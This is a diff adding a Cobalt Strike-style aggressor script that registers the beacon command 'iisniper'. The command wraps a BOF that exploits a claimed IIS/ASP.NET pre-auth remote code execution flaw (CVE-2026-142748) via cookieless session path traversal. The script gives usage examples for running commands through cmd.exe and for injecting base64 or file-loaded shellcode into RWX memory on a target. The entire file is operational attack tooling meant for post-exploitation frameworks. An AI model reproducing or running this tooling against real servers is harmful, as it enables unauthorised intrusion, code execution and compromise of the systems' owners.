@@ -1,0 +1,50 @@
+beacon_command_register(
+    "iisniper",
+    "CVE-2026-142748 IIS pre-auth RCE via ASP.NET cookieless session path traversal (T1190)",
+    "Usage: iisniper <target_url> [mode:payload]\n\n"
+    . "Exploits CVE-2026-142748 to achieve pre-auth RCE on IIS + ASP.NET Framework 4.x.\n"
+    . "Injects VB.NET code via cookieless session URL path traversal to WinSxS webadmin.\n\n"
+    . "Modes:\n"
+    . "  (no arg)              CHECK     — confirms RCE via body marker\n"
+    . "  exec:<command>        EXEC      — runs command via cmd.exe, returns stdout\n"
+    . "  shellcode:<b64>       SHELLCODE — raw shellcode injection (VirtualAlloc RWX + thread)\n"
+    . "  shellcode-file:<path> SHELLCODE — reads raw shellcode from file on disk\n\n"
+    . "Uses raw sockets (HTTP only). Dinosn path format.\n\n"
+    . "Examples:\n"
+    . "  iisniper http://10.0.0.5                              (check only)\n"
+    . "  iisniper http://10.0.0.5 exec:whoami /all              (run command)\n"
+    . "  iisniper http://10.0.0.5 shellcode:kJCQ0PBk...         (inject shellcode)\n"
+    . "  iisniper http://10.0.0.5 shellcode-file:/var/test.bin   (shellcode from file)\n"
+);
+
+alias iisniper {
+    local('$bid $bof $args $url $sc $i');
+    $bid = $1;
+    $url = $2;
+    if ($url eq "" || $url is $null) {
+        berror($bid, "Usage: iisniper <url> [exec:<cmd with args> | b64_shellcode]");
+        return;
+    }
+    # Join all remaining args (supports multi-word: exec:whoami /all)
+    # @_ is 0-indexed: @_[0]=bid, @_[1]=url, @_[2]=$3, @_[3]=$4, ...
+    $sc = "";
+    for ($i = 2; $i < size(@_); $i++) {
+        if ($sc ne "") { $sc = $sc . " "; }
+        $sc = $sc . @_[$i];
+    }
+    if ($sc is $null) { $sc = ""; }
+    if (indexOf($sc, "shellcode-file:") == 0) {
+        local('$filepath $handle $raw $b64');
+        $filepath = substr($sc, 15);
+        $handle = openf($filepath);
+        $raw = readb($handle, -1);
+        closef($handle);
+        $b64 = base64_encode($raw);
+        $sc = "shellcode:" . $b64;
+        btask($bid, "IISniper: loaded " . strlen($b64) . " bytes b64 from " . $filepath);
+    }
+    $bof = readbof($bid, "iisniper", $null, "T1190");
+    $args = bof_pack($bid, "zz", $url, $sc);
+    btask($bid, "IISniper: $url $sc");
+    beacon_inline_execute($bid, $bof, "go", $args);
+}
